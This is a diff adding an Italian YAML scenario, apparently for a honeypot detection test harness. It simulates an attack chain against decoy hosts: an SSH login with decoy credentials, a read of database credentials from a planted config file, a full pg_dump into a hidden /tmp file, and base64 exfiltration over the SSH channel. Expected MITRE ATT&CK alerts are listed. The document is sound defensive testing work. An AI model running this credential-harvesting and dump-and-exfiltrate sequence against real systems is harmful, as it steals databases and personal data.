@@ -1,0 +1,60 @@
+# Catena E: esfiltrazione. Come la D passa dall'esca SSH, ma copia l'intero database.
+# Fa il dump con pg_dump dentro l'esca, lo comprime in un file nascosto e lo porta fuori dal canale
+# SSH, codificato in base64. Lascia il file nell'esca: scripts/reset-esche.sh deve toglierlo.
+scenario_id: e-esfiltrazione
+description: Copia del database dall'esca SSH e uscita dei dati dal canale SSH
+# Come nella catena D: il runner contatta solo l'esca SSH, che a sua volta raggiunge il database.
+allowed_targets:
+  - srv-backup-01:22
+  - db-prod.internal:5432
+
+# Credenziali di partenza: dati dell'esca, gli stessi di .env.example (DECOY_USERS).
+vars:
+  ssh_user: admin
+  ssh_password: "Estate2024!"
+
+steps:
+  # 1. Lettura dell'honeytoken HT-03.
+  - id: leggi-honeytoken
+    type: ssh
+    target: srv-backup-01:22
+    user: ${ssh_user}
+    password: ${ssh_password}
+    command: cat /opt/backup/backup.conf
+    timeout_seconds: 15
+    extract:
+      db_host: 'DB_HOST=(\S+)'
+      db_name: 'DB_NAME=(\S+)'
+      db_user: 'DB_USER=(\S+)'
+      ht03: 'DB_PASSWORD=(\S+)'
+
+  # 2. Dump completo. "pipefail": se pg_dump fallisce lo step fallisce, anche se gzip riesce.
+  - id: copia-database
+    type: ssh
+    target: srv-backup-01:22
+    user: ${ssh_user}
+    password: ${ssh_password}
+    command: set -o pipefail; PGPASSWORD='${ht03}' pg_dump -h ${db_host} -U ${db_user} ${db_name} | gzip > /tmp/.cache-db.gz && zgrep -c '@' /tmp/.cache-db.gz
+    timeout_seconds: 30
+    extract:
+      righe_con_email: '^([1-9][0-9]*)'
+
+  # 3. I dati escono dal canale SSH: H4sI è l'inizio di ogni file gzip in base64.
+  - id: porta-fuori-i-dati
+    type: ssh
+    target: srv-backup-01:22
+    user: ${ssh_user}
+    password: ${ssh_password}
+    command: base64 -w0 /tmp/.cache-db.gz
+    timeout_seconds: 30
+    extract:
+      dati: '^(H4sI[A-Za-z0-9+/=]+)$'
+
+expected:
+  alerts:
+    - technique: T1078      # Valid Accounts: login SSH
+      trap: ssh
+    - technique: T1552.001  # Credentials In Files: lettura di backup.conf (HT-03)
+      trap: ssh
+    - technique: T1078      # Valid Accounts: uso di HT-03 sul database, dall'esca SSH
+      trap: db
